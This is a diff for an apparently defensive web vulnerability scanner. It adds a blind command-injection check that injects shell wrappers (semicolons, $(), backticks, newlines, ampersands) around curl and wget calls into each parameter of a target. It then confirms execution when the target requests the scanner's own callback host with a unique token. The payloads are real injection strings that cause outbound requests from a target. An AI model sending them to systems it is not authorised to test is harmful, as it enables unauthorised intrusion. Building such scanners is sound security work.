@@ -53,6 +53,45 @@ _SHELL_ERROR_RE = re.compile(
 )
 
 # Time-based blind threshold — server must respond >3s slower than baseline
+# Blind RCE proven by a callback. CLOSED allowlist — the
+# command is built here from these templates only (never operator/LLM text),
+# its sole effect is one HTTP request to OUR collaborator with a per-payload
+# token: no pipe, no redirection, no download-and-execute, nothing written
+# (wget --spider fetches headers only). Every built payload still passes the
+# triage/payload_safety gate before it is sent.
+_OOB_WRAPPERS = (
+    ";{cmd};",        # unix sequence
+    "$({cmd})",       # unix command substitution
+    "`{cmd}`",        # unix backticks
+    "\n{cmd}\n",    # newline-separated (form fields, line-oriented shells)
+    "& {cmd} &",      # windows/unix separator
+)
+# curl in every wrapper; wget (images without curl) only in the two most
+# common unix contexts — 7 probes per param keeps the phase cheap.
+_OOB_COMMANDS = (
+    ("curl -s {url}", _OOB_WRAPPERS),
+    ("wget -q --spider {url}", _OOB_WRAPPERS[:2]),
+)
+_OOB_SETTLE_S = 2.0
+
+
+def build_oob_payloads(host: str, port: int, issue_token) -> List[tuple]:
+    """(payload, token) pairs from the closed allowlist. Payloads the safety
+    gate flags are dropped (none should be — the gate is the backstop)."""
+    from dast.triage.payload_safety import classify
+
+    out: List[tuple] = []
+    for template, wrappers in _OOB_COMMANDS:
+        for wrapper in wrappers:
+            token = issue_token()
+            cmd = template.format(url=f"http://{host}:{port}/{token}")
+            payload = wrapper.format(cmd=cmd)
+            if classify(payload, "cmdi").is_destructive:
+                continue
+            out.append((payload, token))
+    return out
+
+
 _TIME_THRESHOLD_S = 3.0
 _SLEEP_DURATION = 4
 # Read timeout for time-based blind probes: the injected sleep stacks on ambient
@@ -133,6 +172,12 @@ class CmdiAgent(VulnAgent):
             finding = await self._probe_bypass_output(
                 target, client, param, bypass_payloads[:12], baseline_body
             )
+            if finding:
+                return [finding]
+
+        if collaborator is not None:
+            finding = await self._probe_oob(
+                target, client, [p for p in probe_params if p.get("name")], collaborator)
             if finding:
                 return [finding]
 
@@ -314,6 +359,65 @@ class CmdiAgent(VulnAgent):
             locations=probe_common.LOCATIONS_CMDI, query_fallback=True,
             forward_payload=True,
         )
+
+    async def _probe_oob(
+        self,
+        target: "CheckTarget",
+        client: "httpx.AsyncClient",
+        params: List[dict],
+        collaborator: "CollaboratorService",
+    ) -> Optional[AgentFinding]:
+        """Blind RCE by callback: send every allowlisted OOB payload into every
+        param, settle ONCE for the endpoint, then check each payload's OWN token
+        (concurrent agents cannot attribute each other's callbacks). A token
+        hit = the command ran."""
+        import asyncio
+
+        sent: List[tuple] = []
+        for param in params:
+            for payload, token in build_oob_payloads(collaborator.host, collaborator.port,
+                                                     collaborator.issue_token):
+                resp = await self._send_probe(target, client, param, payload)
+                sent.append((param, payload, token, resp))
+                if collaborator.was_hit(token):
+                    break
+            if sent and collaborator.was_hit(sent[-1][2]):
+                break
+        if not sent:
+            return None
+        if not any(collaborator.was_hit(t) for _, _, t, _ in sent):
+            await asyncio.sleep(_OOB_SETTLE_S)
+        for param, payload, token, resp in sent:
+            if not collaborator.was_hit(token):
+                continue
+            raw_req, raw_resp = _fmt_http_pair(resp) if resp is not None else ("", "")
+            log_event("cmdi", "finding",
+                      f"Blind command injection confirmed by OOB callback on {target.url}",
+                      url=target.url, finding="cmdi OOB", source="agent")
+            return AgentFinding(
+                title="OS Command Injection — Blind (OOB Callback)",
+                proof_level=4,
+                proof_step="oob_callback",
+                severity="critical",
+                cwe="CWE-78",
+                attack_type="cmdi",
+                evidence=(
+                    f"Parameter '{param['name']}' with payload {payload!r} made the server "
+                    f"request the collaborator with token {token!r} — the injected command "
+                    f"executed (allowlisted callback only: one HTTP request, nothing written)."
+                ),
+                confirmed=True,
+                payload=payload,
+                parameter=param["name"],
+                url=target.url,
+                request_method=target.method,
+                bypass_validation=True,
+                raw_request=raw_req,
+                raw_response=raw_resp[:2000],
+                extracted_data={"note": "command execution proven by token-scoped callback",
+                                "callback_token": token},
+            )
+        return None
 
     async def _probe_time_based(
         self,
